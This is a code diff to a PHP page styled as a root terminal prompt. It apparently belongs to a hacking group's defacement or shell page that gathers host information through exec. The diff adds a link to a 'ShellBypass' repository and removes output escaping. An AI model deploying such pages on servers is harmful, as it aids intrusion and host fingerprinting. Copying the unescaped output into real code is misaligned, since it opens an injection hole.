@@ -1,6 +1,6 @@
 <?php
 $user_prompt = "root@chmod0777:~$ whoami";
-$last_prompt = "root@chmod0777:~$ Gotchu!";
+$last_prompt = 'root@chmod0777:~$ <a style="color: black;" href="https://github.com/ShellBypassID/scriptindex">Gotchu!</a>';
 function getSystemInfo() {
     $user = get_current_user();
     if (function_exists('exec')) {
@@ -176,7 +176,7 @@ $info_block = implode("\n", $output_lines);
 <div class="container">
     <div class="chmod0777-line"><?php echo htmlspecialchars($user_prompt); ?></div>
     <div class="info-RibelCyberTeam-block"><?php echo htmlspecialchars($info_block); ?></div>
-    <div class="gotchu-cmd"><?php echo htmlspecialchars($last_prompt); ?></div>
+    <div class="gotchu-cmd"><?php echo $last_prompt; ?></div>
 </div>
 </body>
 </html>
